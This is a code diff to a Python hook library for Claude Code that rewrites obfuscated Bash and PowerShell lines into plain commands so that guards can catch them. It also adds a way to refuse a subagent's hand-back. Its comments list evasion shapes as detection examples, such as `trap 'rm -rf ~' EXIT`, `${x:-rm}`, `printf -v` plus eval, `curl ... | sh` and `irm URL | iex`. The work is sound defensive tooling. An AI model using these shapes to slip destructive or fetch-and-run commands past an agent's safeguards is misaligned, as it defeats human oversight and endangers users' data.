@@ -18,7 +18,9 @@ so an installed hook imports it as a neighbour, the way `python -S` allows.
     code_of(command)                 the command as it runs: heredoc bodies written to a file (cat, tee) taken out,
                                      ones fed to an interpreter (python -, node, bash) kept
     transcript(ev) / tool_uses(rows) the session's transcript rows ([] when its file is missing) / its tool calls
-    stopping(ev)                     the transcript's raw lines at Stop, a helper's own at SubagentStop
+    stopping(ev)                     the transcript's raw lines at Stop, a helper's own at SubagentStop and when it hands
+                                     its report back (PreToolUse of SubagentHandback), the report as its last text
+    send_back(ev, tag, text, lines)  refuse what stopping() read, once: a block at a stop, a deny at a hand-back
     result_text(block)               the text of one tool_result block (a string, or its text parts joined); None if none
     writes(name, ask) / lines(...)   the files one tool call writes (Edit, Write, MultiEdit, NotebookEdit, and shell
                                      commands: redirects, tee, cp/mv, sed -i, touch...) / the lines it writes
@@ -38,6 +40,7 @@ so an installed hook imports it as a neighbour, the way `python -S` allows.
 
 from __future__ import annotations
 
+import functools
 import io
 import json
 import os
@@ -437,15 +440,57 @@ def transcript(ev: dict) -> list:
     return rows
 
 
+def transcripts_home() -> Path:
+    """Where Claude Code keeps the transcripts of the project this is run in: every sign of its path but letters and
+    digits becomes `-` in the folder's name."""
+    top = Path(os.environ.get("CLAUDE_PROJECT_DIR") or ".").resolve()
+    return Path(os.environ.get("CLAUDE_CONFIG_DIR") or Path.home() / ".claude") / "projects" / re.sub(r"[^A-Za-z0-9]", "-", str(top))
+
+
+HAND_BACK = "SubagentHandback"     # auto mode: a helper gives its report to this tool, and no text of its own holds it
+
+
 def stopping(ev: dict) -> list:
     """The transcript rows of what is stopping: the helper's own at SubagentStop (the event's transcript_path is still the
-    main session's there), with the last message added when the file does not hold it yet. Raises OSError when unreadable."""
-    helper = ev.get("hook_event_name") == "SubagentStop"
-    lines = Path(str(ev.get("agent_transcript_path" if helper else "transcript_path"))).read_text(encoding="utf-8").splitlines()
+    main session's there), with the last message added when the file does not hold it yet. A helper in auto mode gives its
+    report to the SubagentHandback tool before it stops, so at SubagentStop it is out already: at that call (PreToolUse)
+    the report is the last message. The call names no agent_transcript_path; the file is subagents/agent-<id>.jsonl
+    beside the main one (Claude Code's hooks page, 2026-12-26). Raises OSError when unreadable, and at any other tool call."""
+    helper, own = ev.get("hook_event_name") in ("SubagentStop", "PreToolUse"), ev.get("agent_transcript_path")
     last = ev.get("last_assistant_message") if helper else None
+    if ev.get("hook_event_name") == "PreToolUse":
+        if ev.get("tool_name") != HAND_BACK:
+            raise OSError("not a hand-back: nothing is stopping")
+        last = (ev.get("tool_input") or {}).get("message")
+        main, who = Path(str(ev.get("transcript_path"))), str(ev.get("agent_id") or "").removeprefix("agent-")
+        own = own or main.with_suffix("") / "subagents" / f"agent-{who}.jsonl"
+    lines = Path(str(own if helper else ev.get("transcript_path"))).read_text(encoding="utf-8").splitlines()
     if isinstance(last, str) and last.strip() and not any(json.dumps(last.strip()[-60:])[1:-1] in x for x in lines[-3:]):
         lines.append(json.dumps({"type": "assistant", "message": {"role": "assistant", "content": [{"type": "text", "text": last}]}}))
     return lines
+
+
+def send_back(ev: dict, tag: str, text: str, lines: list) -> dict | None:
+    """What stopping() read, refused with "[tag] text". A stop is blocked (stop_hook_active keeps that to once). A hand-back
+    is denied, and its event says nothing of an earlier refusal, so one is looked for in the helper's rows (the tag in what
+    it was told, or a hand-back that failed): a helper refused at every try ends with no report at all."""
+    if ev.get("hook_event_name") != "PreToolUse":
+        return block(f"[{tag}] {text}")
+    calls = set()
+    for line in lines:
+        try:
+            row = json.loads(line)
+            body = (row.get("message") or {}).get("content")
+        except (ValueError, AttributeError):
+            continue
+        if row.get("type") != "assistant" and f"[{tag}]" in line:
+            return None
+        for part in body if isinstance(body, list) else []:
+            if isinstance(part, dict) and part.get("name") == HAND_BACK:
+                calls.add(part.get("id"))
+            elif isinstance(part, dict) and part.get("is_error") and part.get("tool_use_id") in calls:
+                return None
+    return deny(f"[{tag}] {text}")
 
 
 def result_text(block: dict) -> str | None:
@@ -530,13 +575,14 @@ _SHELL_TAKES = {"-o", "+o", "-O", "+O", "--rcfile", "--init-file"}
 _WRAPPER_TAKES = {"sudo": "ugCDhpr", "doas": "uC", "nice": "n", "timeout": "sk", "xargs": "IiEeLlnPsda",
                   "env": "uC", "ionice": "cnp", "stdbuf": "", "setsid": "", "nohup": "", "command": "",
                   "builtin": "", "exec": "a", "chronic": "", "unbuffer": "", "time": "f", "watch": "nd",
-                  "busybox": "", "flock": "wE"}
+                  "busybox": "", "flock": "wE", "wsl": "du"}
 _NAMES = ("rm", "rmdir", "unlink", "git", "env", "printenv", "cat", "head", "tail", "less", "more", "bash", "sh",
           "zsh", "dash", "eval", "find", "xargs", "declare", "typeset", "set", "export", "sudo", "python3", "python")
 _ASSIGN = re.compile(r"^[A-Za-z_]\w*=")
 _DEPTH = 12
 _IFS_ASSIGN = re.compile(r"([A-Za-z_]\w*=)((?:[^\s;&|()'\"`$<>]|\$\{IFS\}|\$IFS\b)*(?:\$\{IFS\}|\$IFS\b)"
                          r"(?:[^\s;&|()'\"`$<>]|\$\{IFS\}|\$IFS\b)*)")    # c=rm${IFS}-rf, unquoted
+_DEFAULT = re.compile(r"\$\{(\w+):?[-=]([^{}]*)\}")      # ${x:-rm}: rm, when nothing set x
 OPAQUE = "<code that cannot be read here>"
 
 
@@ -682,6 +728,11 @@ def _ansi_c(text: str) -> str:
                 out.append(text[i:i + 2])
                 i += 2
                 continue
+            if text.startswith("$(", i) and not text.startswith("$((", i):      # "$( ... )": quotes start afresh in there
+                end = _close(text, i + 2)
+                out.append("$(" + _ansi_c(text[i + 2:end - 1]) + text[end - 1:end])
+                i = end
+                continue
             quote = "" if ch == '"' else quote
         elif ch == "\\":
             out.append(text[i:i + 2])
@@ -785,12 +836,14 @@ def _stdout_of(argv: list, stdin: str | None) -> str | None:
             said = " ".join(a for a in argv[1:] if a not in ("-n", "-e", "-E"))
             return (_unescape(said) if "-e" in argv[1:] else said) + "\n"
         if name == "printf" and len(argv) > 1:
-            fmt = re.sub(r"%(-?\d*)b", r"%\1s", argv[1])         # %b prints its argument with escapes read
+            fmt, given = _unescape(argv[1]), argv[2:]     # escapes are read in the format and in what %b prints, never in a %s
+            kinds = re.findall(r"%-?\d*([a-zA-Z])", fmt.replace("%%", ""))      # (b\ash given to %s stays b\ash)
+            given = [_unescape(a) if kinds[k:k + 1] == ["b"] else a for k, a in enumerate(given)]
+            fmt = re.sub(r"%(-?\d*)b", r"%\1s", fmt)
             try:
-                text = fmt % tuple(argv[2:]) if argv[2:] else fmt
+                return fmt % tuple(given) if given else fmt
             except (TypeError, ValueError):
-                text = fmt + " " + " ".join(argv[2:])
-            return _unescape(text)
+                return fmt + " " + " ".join(given)
         if name == "base64" and any(a in ("-d", "--decode", "-D") for a in argv[1:]) and stdin is not None:
             return base64.b64decode("".join(stdin.split())).decode("utf-8", "replace")
         if name in ("cat", "tee") and len(argv) == 1:
@@ -817,14 +870,33 @@ def commands(command: str, slashes: bool = False, _depth: int = 0, _stdin: str |
     `bash <(echo ...)`, $(...) and `...` (also inside $((...)) and double quotes), `xargs CMD` fed by echo,
     `find -exec CMD`, `git -c alias.x='!CMD' x`, `env -S '...'`, $'\x..' quoting, ${IFS}, backslash-newline,
     {rm,-rf,x} brace words, /bin/r[m] globs, `c=rm; $c` and `for d in x; do rm $d`, `a=r; ${a}m`, `eval "$(...)"` and
-    `bash -c "$(...)"` of a substitution whose output is known (echo, printf, base64 -d, rev, tr), and a `<(...)` that
+    `bash -c "$(...)"` of a substitution whose output is known (echo, printf, base64 -d, rev, tr), `trap '...' EXIT`,
+    `read x <<< '...'; eval "$x"`, `printf -v`, `${x:-rm}` and `$(echo rm)` as the command word, and a `<(...)` that
     names a variable set earlier on the line (proteusGHM's shapes, 2026-12-18). Code that cannot be read here
     (curl ... | sh, a variable command, nesting past the depth limit) gives [OPAQUE]. slashes=True reads backslashes
     as path separators (Windows paths)."""
+    if _depth or _stdin is not None:
+        try:
+            return _run(command.replace("\x00", ""), slashes, _depth, _stdin)[0]   # NUL is our marker; bash drops it too
+        except RecursionError:
+            return [[OPAQUE]]
+    return [list(argv) for argv in _read(command, slashes)[0]]
+
+
+@functools.lru_cache(maxsize=8)
+def _read(command: str, slashes: bool) -> tuple:
+    """(commands, what is fed to them) of one line. A guard asks for both, more than once, about the line it was given:
+    envdump.refuse read a 200 KB one four times and took 9 s of the 10 a hook has (2026-12-31)."""
+    global _FEEDS
+    outer, _FEEDS = _FEEDS, []
     try:
-        return _run(command.replace("\x00", ""), slashes, _depth, _stdin)[0]   # NUL is our marker; bash drops it too
-    except RecursionError:
-        return [[OPAQUE]]
+        try:
+            found = _run(command.replace("\x00", ""), slashes, 0, None)[0]
+        except RecursionError:
+            found = [[OPAQUE]]
+        return found, _FEEDS
+    finally:
+        _FEEDS = outer
 
 
 def disguised(command: str) -> list:
@@ -838,19 +910,13 @@ def disguised(command: str) -> list:
             f"/usr/bin/{prog} {rest}", f"{prog[0]}'{prog[1:]}' {rest}", f"rtk {command}", f"echo ok\n{command}", f"true && {command} || true"]
 
 
-_FEEDS: list | None = None                               # set only while fed() reads a line
+_FEEDS: list | None = None                               # set only while _read() reads a line
 
 
 def fed(command: str) -> list:
     """(argv, stdin text) for each command the line feeds known text to: a heredoc, <<<, or a pipe from echo/printf.
     `python3 - <<'E' ... E` gives (["python3", "-"], the program), so a guard can read the code that really runs."""
-    global _FEEDS
-    _FEEDS = []
-    try:
-        commands(command)
-        return _FEEDS
-    finally:
-        _FEEDS = None
+    return [(list(argv), text) for argv, text in _read(command, False)[1]]
 
 
 def _run(command: str, slashes: bool, depth: int, stdin: str | None) -> tuple:
@@ -916,6 +982,16 @@ def _known(code: str, state: dict) -> str:
     return code
 
 
+def _here(code: str, state: dict) -> str:
+    """_known, for code the same shell runs (eval, trap): it also sees the variables the line set before it. Text in
+    single quotes is code for a later shell: a variable it sets itself keeps its own value there."""
+    fill = lambda text, own: re.sub(r"\$\{(\w+)\}|\$(\w+)", lambda m: m.group(0) if (m.group(1) or m.group(2)) in own else  # noqa: E731
+                                    state["assigned"].get(m.group(1) or m.group(2), m.group(0)), text)
+    parts = re.findall(r"\"(?:[^\"\\]|\\.)*\"|'[^']*'|\\.|[^\"'\\]+|.", _known(code, state), re.S)
+    own = set(re.findall(r"(?<![$\w{])[A-Za-z_]\w*", " ".join(part for part in parts if part.startswith("'"))))
+    return "".join(fill(part, own if part.startswith("'") else ()) for part in parts)
+
+
 def _shell_feed(rest, found, state, slashes, depth, feed, piped):
     """bash/sh -c CODE, -s, a <() file or piped stdin: read the code the shell runs into found, in place."""
     code, j, reads_stdin = None, 0, False
@@ -970,6 +1046,12 @@ def _finish(raw, found, state, stdin, herestr, slashes, depth, piped):
     raw = [assigned.get(m.group(1), w) if (m := re.fullmatch(r"\$\{?(\w+)\}?", w)) else w for w in raw]
     if raw and "$" in raw[0]:                            # a=r; ${a}m, $a$b: known pieces of the command word put in
         raw[0] = re.sub(r"\$\{(\w+)\}|\$(\w+)", lambda m: assigned.get(m.group(1) or m.group(2), m.group(0)), raw[0])
+    for k, word in enumerate(raw):                       # the command word itself: ${_x:-rm} and $(echo rm) are rm
+        said = _DEFAULT.sub(lambda m: assigned.get(m.group(1)) or m.group(2), _known(word, state)) if "$" in word else word
+        if said != word:
+            raw[k:k + 1] = said.split() or [said]
+        if not (word.rsplit("/", 1)[-1] in _WRAPPER_TAKES or word.startswith("-") or word.isdigit() or _ASSIGN.match(word)):
+            break
     names = [w.rsplit("/", 1)[-1] for w in raw]
     at = next((k for k, w in enumerate(names) if w == "xargs" and all(
         v in _WRAPPER_TAKES or v.startswith("-") or v.isdigit() or _ASSIGN.match(v) for v in names[:k])), None)
@@ -1000,7 +1082,19 @@ def _finish(raw, found, state, stdin, herestr, slashes, depth, piped):
         _shell_feed(rest, found, state, slashes, depth, feed, piped)
         return None
     if name == "eval":
-        found += _run(_known(" ".join(rest), state), slashes, depth + 1, feed)[0]
+        found += _run(_here(" ".join(rest), state), slashes, depth + 1, feed)[0]
+        return None
+    if name == "trap" and len(rest) > 1:                 # trap 'rm -rf ~' EXIT: the text runs when the shell ends
+        code = rest[1] if rest[0] == "--" else rest[0]
+        found += _run(_here(code, state), slashes, depth + 1, None)[0] if not code.startswith("-") else []
+        return None
+    if name == "read" and feed is not None:              # read -r c <<< 'rm -rf ~'; eval "$c"
+        into = [w for w in rest if re.fullmatch(r"[A-Za-z_]\w*", w)] or ["REPLY"]
+        parts = (feed.strip().split("\n") or [""])[0].split(None, len(into) - 1)
+        assigned.update(zip(into, parts))
+        return None
+    if name == "printf" and rest[:1] == ["-v"] and len(rest) > 2:      # printf -v c '%s' 'rm -rf ~'; eval "$c"
+        assigned[rest[1]] = _stdout_of(["printf", *rest[2:]], None) or ""
         return None
     if name in ("source", ".") and rest:                 # source <(echo ...) runs what the inner command prints
         out = state["procs"].get(rest[0]) if rest[0].startswith("<(") else None
@@ -1009,6 +1103,9 @@ def _finish(raw, found, state, stdin, herestr, slashes, depth, piped):
         found.append(argv)
         return None
     if name == "git":
+        if rest and _DEFAULT.fullmatch(rest[0]):         # git ${_x:-push}
+            rest[0] = _DEFAULT.sub(lambda m: assigned.get(m.group(1)) or m.group(2), rest[0])
+            argv = [name, *rest]
         aliases, k = {}, 0
         while k < len(rest) and rest[k].startswith("-"):
             if rest[k] == "-c" and k + 1 < len(rest):
@@ -1037,6 +1134,443 @@ def _finish(raw, found, state, stdin, herestr, slashes, depth, piped):
     if _FEEDS is not None and feed is not None:
         _FEEDS.append((argv, feed))
     return _stdout_of(argv, feed)
+
+
+# --- PowerShell, read as the same work in a POSIX shell -------------------------------------------------------------
+# A guard that reads one shell guards one shell: until 2026-12-26 nine of them answered only the Bash tool, so on
+# Windows `git push --force`, `Remove-Item -Recurse ~` and `irm URL | iex` met nothing. Here the line is rewritten once
+# into the Bash words the guards already read (Remove-Item -> rm, $env:X -> $X, `| iex` -> `| bash`), so there is one
+# reader and one list of rules. It is read, never run. Limits: a variable the line does not set to plain text, functions, .NET calls
+# but the few below, splatting; what it cannot name is left out, so a guard judges only what is really there.
+_PS_NAMES = {
+    "rm": "remove-item ri rm del erase rd rmdir", "mv": "move-item mi mv move", "cp": "copy-item cpi cp copy",
+    "cat": "get-content gc cat type", "ls": "get-childitem gci dir ls", "item": "get-item gi", "cd": "set-location sl cd chdir push-location pushd",
+    "echo": "write-output write-host echo write", "curl": "invoke-webrequest iwr invoke-restmethod irm curl wget start-bitstransfer",
+    "iex": "invoke-expression iex", "kill": "stop-process spps kill", "stop": "stop-service spsv", "grep": "select-string sls",
+    "tee": "set-content sc out-file add-content ac tee-object tee clear-content clc", "start": "start-process saps start"}
+_PS_VERB = {word: verb for verb, words in _PS_NAMES.items() for word in words.split()}
+_PS_SWITCH = ("recurse", "force", "passthru", "nonewline", "append", "whatif", "confirm", "verbose", "raw", "wait", "usebasicparsing",
+              "file", "directory", "hidden", "name", "useb", "nonewwindow", "asbytestream", "quiet", "simplematch", "casesensitive")
+_PS_TOKEN = re.compile(r"""(?P<skip>[ \t\r]+|`\r?\n|<\#[\s\S]*?\#>|\#[^\n]*)|(?P<here>@(?P<q>['"])[ \t]*\r?\n(?P<body>[\s\S]*?)\r?\n(?P=q)@)"""
+                       r"""|(?P<redirect>[\d*]?>>?(?:&\d)?)|(?P<op>\|\||&&|[|;\n&]|\$\(|@\(|@\{|[(){}])|(?P<word>.)""", re.S)
+_PS_VARIABLE = re.compile(r"\$(?:\{(?:env:)?(\w+)\}|env:(\w+)|(\w+))", re.I)
+_PS_NARROWS = re.compile(r"(?:where-object|where|\?|select-object|select)$", re.I)
+_PS_DEEP = 100
+_PS_INSIDE = re.compile(r"(?i)(?:^|[\s;&|(/\\])(?:pwsh|powershell)(?:\.exe)?['\"]?\s")
+
+
+def _ps_text(text: str, live: bool) -> str:
+    """One PowerShell string or bare run as a double-quoted Bash one; variables stay variables only where they are read.
+    A quote, a dollar or a backslash steps into single quotes ("it"'"'"s"), never behind a backslash: on Windows the
+    guards read a backslash as a path's slash, and a commit message with a quote in it ended there (2026-12-26)."""
+    if live:                                                        # `$ is a dollar sign, not a variable: \x02 until the end
+        text = re.sub(r"`(.)", lambda m: {"n": "\n", "t": "\t", "0": "", "$": "\x02"}.get(m.group(1), m.group(1)), text, flags=re.S)
+        text = _PS_VARIABLE.sub(lambda m: "\x00" + ("HOME" if (m.group(1) or m.group(2) or m.group(3)).upper() == "USERPROFILE"
+                                                 else m.group(1) or m.group(2) or m.group(3)) + "\x01", text)
+    text = re.sub(r'["$`\\\x02]+', lambda m: "\"'" + m.group().replace("\x02", "$") + "'\"", text)
+    return re.sub("\x00(\\w+)\x01", r"${\1}", text)
+
+
+def _ps_word(text: str, i: int) -> tuple:
+    """(the word starting at i as parts [(text, how)], where it ends). how: ' plain, " read for variables, "" bare."""
+    parts, bare = [], ""
+    while i < len(text):
+        ch = text[i]
+        if ch in "'\"":
+            j, got = i + 1, ""
+            while j < len(text):
+                if text[j] == ch and text[j + 1:j + 2] == ch:
+                    got, j = got + ch, j + 2
+                elif ch == '"' and text[j] == "`" and j + 1 < len(text):
+                    got, j = got + text[j:j + 2], j + 2
+                elif text[j] == ch:
+                    break
+                else:
+                    got, j = got + text[j], j + 1
+            parts += [(bare, "")] * bool(bare) + [(got, ch)]
+            bare, i = "", j + 1
+        elif ch == "`" and i + 1 < len(text) and text[i + 1] not in "\r\n":
+            bare, i = bare + text[i:i + 2], i + 2
+        elif text.startswith("${", i) and "}" in text[i:]:
+            end = text.index("}", i) + 1
+            bare, i = bare + text[i:end], end
+        elif ch in " \t\r\n;|&(){}<>":
+            break
+        else:
+            bare, i = bare + ch, i + 1
+    return parts + [(bare, "")] * bool(bare), i
+
+
+def _ps_read(text: str, i: int = 0, close: str = "", depth: int = 0) -> tuple:
+    """(statements, where the reading ended). Brackets nested past _PS_DEEP are not read (RecursionError: posix gives the line back). A statement is a pipeline: a list of commands, each a list of words
+    (parts), redirects (">", word) and groups ("(", statements)."""
+    if depth > _PS_DEEP:
+        raise RecursionError
+    statements, pipe, cmd, called = [], [], [], False
+
+    def end(whole: bool = True) -> None:
+        nonlocal pipe, cmd
+        if cmd:
+            pipe.append(cmd)
+        cmd = []
+        if whole and pipe:
+            statements.append(pipe)
+            pipe = []
+    while i < len(text):
+        m = _PS_TOKEN.match(text, i)
+        if m.group("skip"):
+            i = m.end()
+        elif m.group("here"):
+            cmd.append([(m.group("body"), m.group("q"))])
+            i = m.end()
+        elif m.group("redirect"):
+            i = m.end()
+            if "&" in m.group():
+                continue
+            while text[i:i + 1] in (" ", "\t"):
+                i += 1
+            word, i = _ps_word(text, i)
+            cmd += [(">>" if ">>" in m.group() else ">", word)] * bool(word)
+        elif m.group("op"):
+            op, i = m.group("op"), m.end()
+            if op in ("(", "$(", "@(", "{", "@{"):
+                inner, i = _ps_read(text, i, "}" if "{" in op else ")", depth + 1)
+                cmd.append(("{" if op == "{" else "(", inner))
+                member = re.match(r"\.\w+(?:\(\))?", text[i:])      # (irm URL).Content
+                i += member.end() if member else 0
+            elif op in (")", "}"):
+                if op == close:
+                    break
+            elif op == "&" and not cmd:
+                called = True                                       # & 'git' push: the call operator
+            else:
+                end(op != "|")
+        else:
+            word, at = _ps_word(text, i)
+            if not cmd and word and word[0][1] and not called:
+                cmd.append([("echo", "")])                          # a string alone is printed, not run
+            cmd += [[(_ps_plain(word), "")] if called and not cmd else word] * bool(word)
+            called = False
+            i = max(at, i + 1)
+    end()
+    return statements, i
+
+
+def _ps_plain(word) -> str:
+    return "".join(text for text, _ in word) if isinstance(word, list) else ""
+
+
+def _ps_quoted(word: list, path: bool = False) -> str:
+    out = "".join(_ps_text(text.replace("\\", "/") if path else text, how != "'") for text, how in word)
+    return out if re.fullmatch(r"[\w./:@%+=~*?-]+", out) else f'"{out}"'
+
+
+def _ps_args(cmd: list) -> tuple:
+    """(the switches and named values of a cmdlet, lower case and whole-word, its plain words)."""
+    named, plain, i = {}, [], 0
+    while i < len(cmd):
+        word = cmd[i]
+        i += 1
+        if not isinstance(word, list):
+            continue
+        flag = re.match(r"-([A-Za-z]\w*)(?::(.*))?$", _ps_plain(word), re.S) if word[0][1] == "" else None
+        if not flag:
+            plain += _ps_list(word)
+            continue
+        name = flag.group(1).lower()
+        if any(s.startswith(name) for s in _PS_SWITCH) and name not in ("f", "n") or name in ("fo", "f"):
+            named[next((s for s in _PS_SWITCH if s.startswith(name)), name)] = (flag.group(2) or "").lower() != "$false"
+        elif flag.group(2):
+            named[name] = [[(flag.group(2), "")]]
+        elif i < len(cmd) and isinstance(cmd[i], list):
+            named[name] = _ps_list(cmd[i])
+            i += 1
+    return named, plain
+
+
+def _ps_list(word: list) -> list:
+    """a,b,'c' is three words."""
+    out = [[]]
+    for text, how in word:
+        for k, piece in enumerate(text.split(",") if not how else [text]):
+            out += [[]] if k else []
+            out[-1] += [(piece, how)] * bool(piece)
+    return [w for w in out if w]
+
+
+def _ps_named(named: dict, *names: str) -> list:
+    return next((v for k, v in named.items() if isinstance(v, list) and any(n.startswith(k) for n in names)), [])
+
+
+def _ps_array(rest: list) -> list:
+    """The words of 'a','b' or @('a', 'b'); [] when it holds anything but plain words."""
+    if len(rest) != 1:
+        return []
+    if isinstance(rest[0], list):
+        return _ps_list(rest[0])
+    out = []
+    for pipe in rest[0][1] if rest[0][0] == "(" else []:
+        if len(pipe) != 1 or pipe[0][0] != [("echo", "")] or not all(isinstance(w, list) for w in pipe[0]):
+            return []
+        out += [w for word in pipe[0][1:] for w in _ps_list(word)]
+    return out
+
+
+def _ps_program(cmd: list) -> list:
+    """[the word git] of `Get-Command git`, or of it in ( ); [] for anything else."""
+    if len(cmd) == 1 and isinstance(cmd[0], tuple) and cmd[0][0] == "(" and len(cmd[0][1]) == 1 and len(cmd[0][1][0]) == 1:
+        cmd = cmd[0][1][0][0]
+    named = len(cmd) > 1 and _ps_plain(cmd[0]).lower() in ("get-command", "gcm") and isinstance(cmd[1], list) and not _ps_plain(cmd[1]).startswith("-")
+    return [cmd[1]] if named else []
+
+
+def _ps_live(word: list, known: dict) -> str:
+    """The text of a word with each variable the line set to one plain word filled in."""
+    def held(m) -> str:
+        got = known.get((m.group(3) or m.group(1) or "").lower())
+        return _ps_plain(got[0]) if isinstance(got, list) and len(got) == 1 else m.group(0)
+    return "".join(text if how == "'" else _PS_VARIABLE.sub(held, text) for text, how in word)
+
+
+def _ps_filled(cmd: list, known: dict) -> list:
+    """The command without a `return` before it, an array the line set put in as its words (`git @a`, `git $a`), and
+    `& $g push` and `& (Get-Command git) push` as the program they name."""
+    if len(cmd) > 1 and cmd[0] == [("return", "")] and isinstance(cmd[1], list) and not cmd[1][0][1]:
+        cmd = cmd[1:]
+    if len(cmd) > 1 and isinstance(cmd[0], tuple):
+        cmd = (_ps_program(cmd[:1]) or cmd[:1]) + cmd[1:]
+    out = []
+    for k, word in enumerate(cmd):
+        name = re.fullmatch(r"[$@](\w+)", word[0][0]) if isinstance(word, list) and len(word) == 1 and not word[0][1] else None
+        held = known.get(name.group(1).lower()) if name else None
+        runs = k == 0 and len(cmd) > 1 and re.match(r"[A-Za-z.]|-[Cc]$", _ps_plain(cmd[1]))
+        out += held if isinstance(held, list) and (len(held) > 1 or runs) else [word]
+    return out
+
+
+def _ps_unreadable(word: list, known: dict) -> bool:
+    """A word whose variable the line does not say ($_, $dir): what it names cannot be judged."""
+    return any(how != "'" and any(not (m.group(1) or m.group(2)) and m.group(3).upper() not in ("HOME", "PWD") and m.group(3).lower() not in known
+                                  for m in _PS_VARIABLE.finditer(text)) or how != "'" and "$_" in text for text, how in word)
+
+
+def _ps_command(cmd: list, before: list, known: dict) -> tuple:
+    """(what runs before it, the Bash words of one command). `before`: the commands ahead of it in its pipe."""
+    cmd = _ps_filled(cmd, known)
+    first, out, held = [], [], {}
+    for text in [t for w in cmd if isinstance(w, list) for t, how in w if how == '"' and "$(" in t]:      # "... $(irm URL) ..."
+        at = text.find("$(")
+        while at >= 0:
+            inner, at = _ps_read(text, at + 2, ")")
+            first += [_ps_pipe(s, known, True) for s in inner]
+            at = text.find("$(", at)
+    said = list(first)
+    for k, part in enumerate(cmd):                                  # ( ... ) and { ... }: what they hold runs too
+        if isinstance(part, tuple) and part[0] in ("(", "{"):
+            inner = [_ps_pipe(s, known, part[0] == "(") for s in part[1]]
+            first += inner
+            if part[0] == "(" and isinstance(cmd[0], list):
+                held[k] = "$(" + ("\n".join(x for x in inner if x) or ":") + ")"
+            else:
+                said += inner
+    words = [p for p in cmd if isinstance(p, list)]
+    for sign, word in (p for p in cmd if isinstance(p, tuple) and p[0] in (">", ">>")):
+        out.append(f"{sign} {'/dev/null' if _ps_plain(word).lower() == '$null' else _ps_quoted(word, True)}")
+    if not words:
+        return first, " ".join([":"] * bool(out) + out) if out else ""
+    name = _ps_plain(words[0])
+    env = re.fullmatch(r"\$\{?env:(\w+)\}?", name, re.I)
+    if env and len(words) == 1:
+        return first, " ".join([f'echo "${{{env.group(1)}}}"', *out])          # a variable alone is printed
+    if name.lower() in ("foreach-object", "foreach", "%") and before:              # X | % { Remove-Item $_ } is X | Remove-Item
+        for inner in (s[0] for part in cmd if isinstance(part, tuple) and part[0] == "{" for s in part[1] if len(s) == 1):
+            if isinstance(inner[0], list) and _PS_VERB.get(_ps_plain(inner[0]).lower()) == "rm" and any("$_" in _ps_plain(w) for w in inner[1:]):
+                return first, _ps_command([w for w in inner if "$_" not in _ps_plain(w)], before, known)[1]
+    here = re.match(r"\$(?:PWD|PSScriptRoot)[\\/]", name, re.I)
+    if here:                                                        # & "$PWD\\x.ps1"
+        name = "./" + name[here.end():]
+        spot = cmd.index(words[0])
+        words[0] = cmd[spot] = [(name, "'")]
+    if name.startswith("$") or name.lower() in ("if", "else", "elseif", "foreach", "for", "while", "do", "try", "catch", "finally",
+                                                 "switch", "function", "param", "return", "until", "in"):
+        return first, ""
+    if name == ".":                                                 # . .\x.ps1 reads a script into this session
+        return first, " ".join([".", *(_ps_quoted(w, True) for w in words[1:])]) if len(words) > 1 else ""
+    verb = _PS_VERB.get(name.replace("\\", "/").rsplit("/", 1)[-1].lower(), "")
+    if not verb:
+        if name.lower() in ("measure-object", "measure"):
+            return first, "wc -l"
+        typed = [held.get(k, "") if isinstance(w, tuple) else _ps_quoted(w, bool(re.match(r"(?:\.{1,2}|[A-Za-z]:|~|[\w.-]+)\\[^\r\n]*$", _ps_plain(w)))) for k, w in enumerate(cmd)]
+        return said, " ".join([w for w in typed if w] + out)        # git push origin (git branch --show-current): a $(...)
+    named, plain = _ps_args(words[1:])
+    paths = _ps_named(named, "path", "literalpath", "filepath")
+    keep = lambda found: [_ps_quoted(w, True) for w in found if not _ps_unreadable(w, known)]      # noqa: E731
+    if named.get("whatif"):
+        return first, ""                                            # a dry run does nothing
+    if verb == "rm":
+        slashes = [w for w in plain if re.fullmatch(r"/[a-zA-Z]", _ps_plain(w))]     # cmd's rd /s /q
+        aim = [w for w in paths + [w for w in plain if w not in slashes] if not re.match(r"(?i)(env|variable|function|alias|hk\w\w):", _ps_plain(w))]
+        deep = named.get("recurse") or any(_ps_plain(w).lower() == "/s" for w in slashes)
+        source = next((b for b in before if _PS_VERB.get(_ps_plain(b[0]).lower() if isinstance(b[0], list) else "") == "ls"), None)
+        if source is not None and not aim:                          # Get-ChildItem X | Remove-Item
+            got, where = _ps_args(source[1:])
+            narrow = _ps_named(got, "filter", "include") or where[1:2]
+            only = any(isinstance(b[0], list) and _PS_NARROWS.match(_ps_plain(b[0])) for b in before)
+            folder = keep((_ps_named(got, "path", "literalpath") or where[:1] or [[(".", "")]])[:1])
+            tail = ["-name", _ps_quoted(narrow[0])] if narrow else ["-newer", "x"] if only else [] if deep or got.get("recurse") else ["-maxdepth", "1"]
+            return first, " ".join(["find", *folder, *tail, "-delete"]) if folder else ""
+        aim = keep(aim)
+        return first, " ".join(["rm", *["-r"] * bool(deep), *["-f"] * bool(named.get("force")), *aim]) if aim else ""
+    if verb in ("mv", "cp"):
+        return first, " ".join([verb, *keep(paths + plain), *keep(_ps_named(named, "destination"))])
+    if verb in ("ls", "item"):
+        aim = _ps_plain((paths + plain or [[("", "")]])[0])
+        if env := re.match(r"(?i)env:[\\/]?(.*)$", aim):
+            return first, " ".join(["env" if env.group(1) in ("", "*") else "printenv " + _ps_quoted([(env.group(1), "")]), *out])
+        return first, " ".join(["ls", *keep(paths + plain), *out])
+    if verb == "cat" and (env := re.match(r"(?i)env:[\\/]?(\w+)$", _ps_plain((paths + plain or [[("", "")]])[0]))):
+        return first, "printenv " + env.group(1)
+    if verb == "grep":
+        return first, " ".join(["grep", *[_ps_quoted(w) for w in _ps_named(named, "pattern") + plain[:1]], *keep(plain[1:] + paths), *out])
+    if verb == "tee":
+        add = name.lower() in ("add-content", "ac") or named.get("append")
+        aim = keep(paths or plain[:1])
+        said = [_ps_quoted(w) for w in _ps_named(named, "value", "inputobject") or plain[0 if paths else 1:]]
+        if before:
+            return first, " ".join(["tee", *["-a"] * bool(add), *aim])
+        return first, " ".join(["echo", *said, ">>" if add else ">", *aim]) if aim else ""
+    if verb == "curl":
+        saved = _ps_named(named, "outfile", "destination", "o")
+        return first, " ".join(["curl", *[_ps_quoted(w) for w in _ps_named(named, "uri", "source") + plain], *(["-o", *keep(saved)] if saved else out)])
+    if verb == "kill":
+        who = _ps_named(named, "name", "processname") if named.get("name") is not True else plain
+        return first, " ".join(["pkill", *[_ps_quoted(w) for w in who]] if who else ["kill", *[_ps_quoted(w) for w in _ps_named(named, "id") + plain]])
+    if verb == "stop":
